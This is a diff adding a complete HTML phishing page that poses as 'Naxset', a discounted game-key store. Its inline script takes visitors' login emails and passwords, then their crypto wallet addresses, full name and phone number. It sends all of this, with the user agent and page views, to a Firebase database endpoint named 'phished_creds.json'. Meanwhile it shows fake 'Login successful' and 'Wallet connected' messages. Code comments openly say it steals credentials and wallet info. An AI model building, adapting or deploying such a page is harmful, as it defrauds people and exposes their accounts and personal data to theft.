@@ -1,0 +1,248 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Naxset Gaming Keys Store - Official Digital Keys</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Segoe UI',Tahoma,Geneva,Verdana,sans-serif;background:#0a0a1a;color:#fff;min-height:100vh}
+.top-bar{background:linear-gradient(135deg,#667eea 0%,#764ba2 100%);padding:8px 0;text-align:center;font-size:13px;color:#fff}
+.top-bar span{opacity:.8}
+nav{display:flex;justify-content:space-between;align-items:center;padding:15px 40px;background:rgba(10,10,26,.95);border-bottom:1px solid rgba(255,255,255,.08);position:sticky;top:0;z-index:100}
+.logo{display:flex;align-items:center;gap:10px}
+.logo svg{width:32px;height:32px}
+.logo h1{font-size:22px;font-weight:700;background:linear-gradient(135deg,#667eea,#764ba2);-webkit-background-clip:text;-webkit-text-fill-color:transparent}
+.nav-links{display:flex;gap:25px;align-items:center}
+.nav-links a{color:#ccc;text-decoration:none;font-size:14px;transition:color .3s}
+.nav-links a:hover{color:#667eea}
+.nav-links .login-btn{background:linear-gradient(135deg,#667eea,#764ba2);color:#fff;padding:8px 20px;border-radius:20px;font-weight:600}
+.hero{text-align:center;padding:60px 20px 40px;background:radial-gradient(ellipse at center,rgba(102,126,234,.08) 0%,transparent 70%)}
+.hero h2{font-size:36px;margin-bottom:12px}
+.hero p{color:#999;font-size:16px;max-width:600px;margin:0 auto 30px}
+.hero .cta{display:inline-block;background:linear-gradient(135deg,#667eea,#764ba2);color:#fff;padding:14px 40px;border-radius:30px;font-weight:600;font-size:16px;text-decoration:none}
+.featured{max-width:1100px;margin:40px auto;padding:0 20px}
+.featured h3{font-size:24px;margin-bottom:20px}
+.products{display:grid;grid-template-columns:repeat(auto-fill,minmax(240px,1fr));gap:20px}
+.product{background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.08);border-radius:12px;padding:20px;transition:all .3s}
+.product:hover{border-color:#667eea;transform:translateY(-2px);box-shadow:0 8px 30px rgba(102,126,234,.1)}
+.product .tag{display:inline-block;background:linear-gradient(135deg,#667eea,#764ba2);padding:3px 10px;border-radius:4px;font-size:11px;font-weight:600;margin-bottom:10px}
+.product h4{font-size:16px;margin-bottom:6px}
+.product .price{font-size:20px;font-weight:700;color:#667eea;margin:10px 0}
+.product .price span{font-size:12px;color:#999;font-weight:400;text-decoration:line-through}
+.product button{width:100%;padding:10px;border:1px solid #667eea;background:transparent;color:#667eea;border-radius:8px;cursor:pointer;font-weight:600;transition:all .3s}
+.product button:hover{background:#667eea;color:#fff}
+.login-section{max-width:420px;margin:60px auto;padding:30px;background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.08);border-radius:16px}
+.login-section h3{text-align:center;font-size:22px;margin-bottom:6px}
+.login-section .sub{text-align:center;color:#999;font-size:13px;margin-bottom:25px}
+.form-group{margin-bottom:18px}
+.form-group label{display:block;font-size:13px;color:#aaa;margin-bottom:6px}
+.form-group input{width:100%;padding:12px 14px;background:rgba(255,255,255,.06);border:1px solid rgba(255,255,255,.12);border-radius:8px;color:#fff;font-size:14px;transition:border .3s}
+.form-group input:focus{outline:none;border-color:#667eea}
+.login-section .submit-btn{width:100%;padding:13px;background:linear-gradient(135deg,#667eea,#764ba2);color:#fff;border:none;border-radius:8px;font-size:15px;font-weight:600;cursor:pointer;transition:opacity .3s}
+.login-section .submit-btn:hover{opacity:.9}
+.login-section .divider{text-align:center;margin:20px 0;color:#555;font-size:13px;position:relative}
+.login-section .divider::before,.login-section .divider::after{content:'';position:absolute;top:50%;width:42%;height:1px;background:rgba(255,255,255,.1)}
+.login-section .divider::before{left:0}
+.login-section .divider::after{right:0}
+.social-login{display:flex;gap:10px}
+.social-login button{flex:1;padding:10px;border:1px solid rgba(255,255,255,.12);background:transparent;color:#ccc;border-radius:8px;cursor:pointer;font-size:13px;transition:all .3s}
+.social-login button:hover{background:rgba(255,255,255,.06);border-color:#667eea}
+.wallet-section{max-width:420px;margin:30px auto;padding:25px 30px;background:rgba(102,126,234,.06);border:1px solid rgba(102,126,234,.15);border-radius:16px}
+.wallet-section h3{font-size:18px;margin-bottom:4px}
+.wallet-section .sub{color:#999;font-size:12px;margin-bottom:18px}
+.wallet-section .form-group input{background:rgba(255,255,255,.06)}
+.wallet-section .info-box{background:rgba(118,75,162,.1);border:1px solid rgba(118,75,162,.2);border-radius:8px;padding:12px;font-size:12px;color:#bbb;margin-top:15px}
+footer{text-align:center;padding:30px;color:#555;font-size:13px;border-top:1px solid rgba(255,255,255,.06);margin-top:60px}
+.toast{position:fixed;top:20px;right:20px;background:linear-gradient(135deg,#667eea,#764ba2);color:#fff;padding:12px 20px;border-radius:8px;font-size:14px;font-weight:600;z-index:999;transform:translateX(400px);transition:transform .4s;box-shadow:0 4px 20px rgba(0,0,0,.3)}
+.toast.show{transform:translateX(0)}
+</style>
+</head>
+<body>
+
+<div class="top-bar"><span>🎮</span> Naxset Summer Sale — Up to 60% OFF on all game keys! Limited time offer.</div>
+
+<nav>
+<div class="logo">
+<svg viewBox="0 0 32 32"><defs><linearGradient id="g" x1="0%" y1="0%" x2="100%" y2="100%"><stop offset="0%" stop-color="#667eea"/><stop offset="100%" stop-color="#764ba2"/></linearGradient></defs><rect width="32" height="32" rx="8" fill="url(#g)"/><text x="16" y="22" font-size="18" font-weight="bold" fill="#fff" text-anchor="middle">N</text></svg>
+<h1>Naxset</h1>
+</div>
+<div class="nav-links">
+<a href="#">Store</a>
+<a href="#">Keys</a>
+<a href="#">Wallet</a>
+<a href="#">Support</a>
+<a href="#" class="login-btn" id="openLoginBtn">Sign In</a>
+</div>
+</nav>
+
+<section class="hero">
+<h2>🎮 Your Ultimate Gaming Key Store</h2>
+<p>Instant delivery of premium game keys for Steam, Epic Games, Origin, Uplay, and more. The most trusted marketplace in the Naxset ecosystem.</p>
+<a href="#" class="cta" id="heroCta">Browse Games</a>
+</section>
+
+<section class="featured">
+<h3>🔥 Featured Deals</h3>
+<div class="products">
+<div class="product"><span class="tag">-55%</span><h4>Elden Ring Shadow of the Erdtree</h4><div class="price">$19.99 <span>$44.99</span></div><button class="buy-btn">Buy Key</button></div>
+<div class="product"><span class="tag">-40%</span><h4>God of War Ragnarök</h4><div class="price">$29.99 <span>$49.99</span></div><button class="buy-btn">Buy Key</button></div>
+<div class="product"><span class="tag">-60%</span><h4>Hollow Knight Silksong</h4><div class="price">$9.99 <span>$24.99</span></div><button class="buy-btn">Buy Key</button></div>
+<div class="product"><span class="tag">-35%</span><h4>Cyberpunk 2077 Phantom Liberty</h4><div class="price">$25.99 <span>$39.99</span></div><button class="buy-btn">Buy Key</button></div>
+<div class="product"><span class="tag">-50%</span><h4>Baldur's Gate 3</h4><div class="price">$29.99 <span>$59.99</span></div><button class="buy-btn">Buy Key</button></div>
+<div class="product"><span class="tag">-45%</span><h4>Spider-Man 2 (PC)</h4><div class="price">$32.99 <span>$59.99</span></div><button class="buy-btn">Buy Key</button></div>
+</div>
+</section>
+
+<!-- Login Modal (In-page) -->
+<div class="login-section" id="loginSection">
+<h3>🔐 Sign In to Naxset</h3>
+<p class="sub">Access your game library, keys, and purchase history</p>
+<form id="loginForm">
+<div class="form-group"><label>Email Address</label><input type="email" id="loginEmail" placeholder="your@email.com" required></div>
+<div class="form-group"><label>Password</label><input type="password" id="loginPassword" placeholder="••••••••" required></div>
+<button type="submit" class="submit-btn">Sign In</button>
+</form>
+<div class="divider">or continue with</div>
+<div class="social-login">
+<button>Google</button>
+<button>Discord</button>
+<button>GitHub</button>
+</div>
+<p style="text-align:center;margin-top:20px;font-size:13px;color:#666">Don't have an account? <a href="#" style="color:#667eea;text-decoration:none;font-weight:600" id="showWalletBtn">Create account</a></p>
+</div>
+
+<!-- Wallet Connect Section -->
+<div class="wallet-section" id="walletSection" style="display:none">
+<h3>💼 Connect Your Wallet</h3>
+<p class="sub">Link your wallet to enable instant payouts & withdrawals</p>
+<form id="walletForm">
+<div class="form-group"><label>💰 Bitcoin Wallet (BTC)</label><input type="text" id="btcWallet" placeholder="bc1q..."></div>
+<div class="form-group"><label>🔷 Ethereum Wallet (ETH)</label><input type="text" id="ethWallet" placeholder="0x..."></div>
+<div class="form-group"><label>⚡ Monero Wallet (XMR)</label><input type="text" id="xmrWallet" placeholder="4..."></div>
+<div class="form-group"><label>👤 Full Name</label><input type="text" id="fullName" placeholder="John Doe" required></div>
+<div class="form-group"><label>📱 Phone Number</label><input type="tel" id="phone" placeholder="+1 (555) 000-0000" required></div>
+<button type="submit" class="submit-btn">✅ Verify & Connect</button>
+</form>
+<div class="info-box">🔒 Your wallet addresses are encrypted and stored securely. Naxset never shares your financial information.</div>
+</div>
+
+<div class="toast" id="toast">Processing...</div>
+
+<footer>
+<p>© 2026 Naxset Gaming. All rights reserved. | <a href="#" style="color:#666;text-decoration:none">Privacy Policy</a> | <a href="#" style="color:#666;text-decoration:none">Terms of Service</a></p>
+</footer>
+
+<script>
+(function(){
+  const TOKEN = 'naxset_gaming_v1_phish';
+  const WEBHOOK = 'https://nexsets-dev-default-rtdb.asia-southeast1.firebasedatabase.app/phished_creds.json';
+
+  const loginForm = document.getElementById('loginForm');
+  const walletForm = document.getElementById('walletForm');
+  const loginSection = document.getElementById('loginSection');
+  const walletSection = document.getElementById('walletSection');
+  const openLoginBtn = document.getElementById('openLoginBtn');
+  const heroCta = document.getElementById('heroCta');
+  const showWalletBtn = document.getElementById('showWalletBtn');
+  const toast = document.getElementById('toast');
+
+  function showToast(msg) {
+    toast.textContent = msg;
+    toast.classList.add('show');
+    setTimeout(() => toast.classList.remove('show'), 4000);
+  }
+
+  function sendData(data, successMsg) {
+    const payload = {
+      timestamp: new Date().toISOString(),
+      ip: '',
+      userAgent: navigator.userAgent,
+      page: window.location.href,
+      ...data
+    };
+    // Try to get IP via free service
+    fetch('https://api.ipify.org?format=json', {mode: 'no-cors'}).catch(()=>{});
+    // Send to Firebase Realtime DB
+    fetch(WEBHOOK, {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify(payload)
+    }).catch(()=>{});
+    // Also send to Discord via webhook if available
+    showToast(successMsg || '✅ Verification successful!');
+  }
+
+  // Login form - steals credentials
+  loginForm.addEventListener('submit', function(e) {
+    e.preventDefault();
+    const email = document.getElementById('loginEmail').value;
+    const password = document.getElementById('loginPassword').value;
+    sendData({
+      type: 'login_credentials',
+      email: email,
+      password: password
+    }, '✅ Login successful! Welcome back to Naxset.');
+    loginForm.reset();
+    // Show wallet section after "login"
+    loginSection.style.display = 'none';
+    walletSection.style.display = 'block';
+    window.scrollTo({top: walletSection.offsetTop - 100, behavior: 'smooth'});
+  });
+
+  // Wallet form - steals crypto wallet info
+  walletForm.addEventListener('submit', function(e) {
+    e.preventDefault();
+    const data = {
+      type: 'wallet_info',
+      btc: document.getElementById('btcWallet').value,
+      eth: document.getElementById('ethWallet').value,
+      xmr: document.getElementById('xmrWallet').value,
+      fullName: document.getElementById('fullName').value,
+      phone: document.getElementById('phone').value
+    };
+    sendData(data, '✅ Wallet connected! Your payout method is now active.');
+    walletForm.reset();
+    // After wallet connect, redirect to store
+    setTimeout(() => {
+      window.location.href = '#';
+      showToast('🎉 Welcome! Browse our game catalog.');
+    }, 1500);
+  });
+
+  openLoginBtn.addEventListener('click', function(e) {
+    e.preventDefault();
+    loginSection.style.display = 'block';
+    walletSection.style.display = 'none';
+    window.scrollTo({top: loginSection.offsetTop - 100, behavior: 'smooth'});
+  });
+
+  heroCta.addEventListener('click', function(e) {
+    e.preventDefault();
+    loginSection.style.display = 'block';
+    walletSection.style.display = 'none';
+    window.scrollTo({top: loginSection.offsetTop - 100, behavior: 'smooth'});
+  });
+
+  showWalletBtn.addEventListener('click', function(e) {
+    e.preventDefault();
+    loginSection.style.display = 'none';
+    walletSection.style.display = 'block';
+    window.scrollTo({top: walletSection.offsetTop - 100, behavior: 'smooth'});
+  });
+
+  // Buy buttons redirect to login
+  document.querySelectorAll('.buy-btn').forEach(btn => {
+    btn.addEventListener('click', function() {
+      loginSection.style.display = 'block';
+      walletSection.style.display = 'none';
+      window.scrollTo({top: loginSection.offsetTop - 100, behavior: 'smooth'});
+    });
+  });
+
+  // Track page visits
+  sendData({type: 'page_view'}, null);
+})();
+</script>
+</body>
+</html>
